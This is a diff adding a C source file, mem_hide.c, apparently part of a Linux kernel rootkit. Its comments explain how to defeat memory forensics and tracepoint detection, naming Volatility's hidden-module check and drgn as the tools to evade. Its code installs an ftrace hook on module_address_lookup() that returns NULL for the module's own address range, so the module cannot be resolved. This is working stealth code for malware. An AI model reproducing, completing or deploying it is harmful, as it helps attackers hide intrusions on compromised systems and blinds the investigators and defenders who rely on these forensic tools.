@@ -1,0 +1,55 @@
+/* mem_hide.c — v6.4x: close the memory-forensics and eBPF/tracepoint gaps.
+ *
+ * Two leaks closed here (a third lives in clear_taint_dmesg.c):
+ *
+ * 1. tracepoint:module:module_load leaks our module name.
+ *    trace_module_load() runs BEFORE do_init_module() (kernel/module/main.c
+ *    2982 vs 2984), so init cannot filter at emission. Handled in
+ *    clear_taint_dmesg.c instead (case 'n' in
+ *    line_contains_sensitive_info) because the trace/trace_pipe read paths
+ *    already text-filter there — a hot-path print_trace_line hook was not
+ *    worth the risk.
+ *
+ * 2. mod_tree still resolves our range: __module_address()/kallsyms path
+ *    finds us though we left the modules list — exactly how Volatility
+ *    linux.hidden_modules and drgn diff the two sets. Hook
+ *    module_address_lookup() and answer NULL for our range.
+ *
+ * Everything keys off nch_self(addr) — no global behaviour change.
+ */
+#include "../include/core.h"
+#include "../include/mem_hide.h"
+#include "../ftrace/ftrace_helper.h"
+#include "../include/selfdefense.h"
+
+/* ---- 2. address lookup ------------------------------------------------ */
+
+static const char *(*orig_module_address_lookup)(unsigned long, unsigned long *,
+                                                 unsigned long *, char **,
+                                                 const unsigned char **, char *);
+
+static notrace const char *
+hooked_module_address_lookup(unsigned long addr, unsigned long *size,
+                             unsigned long *offset, char **modname,
+                             const unsigned char **modbuildid, char *namebuf)
+{
+    if (nch_self(addr))
+        return NULL;
+    return orig_module_address_lookup(addr, size, offset, modname,
+                                      modbuildid, namebuf);
+}
+
+static struct ftrace_hook mm_hooks[] = {
+    HOOK("module_address_lookup", hooked_module_address_lookup,
+                                  &orig_module_address_lookup),
+};
+
+notrace int mem_hide_init(void)
+{
+    return fh_install_hooks(mm_hooks, ARRAY_SIZE(mm_hooks));
+}
+
+notrace void mem_hide_exit(void)
+{
+    fh_remove_hooks(mm_hooks, ARRAY_SIZE(mm_hooks));
+}
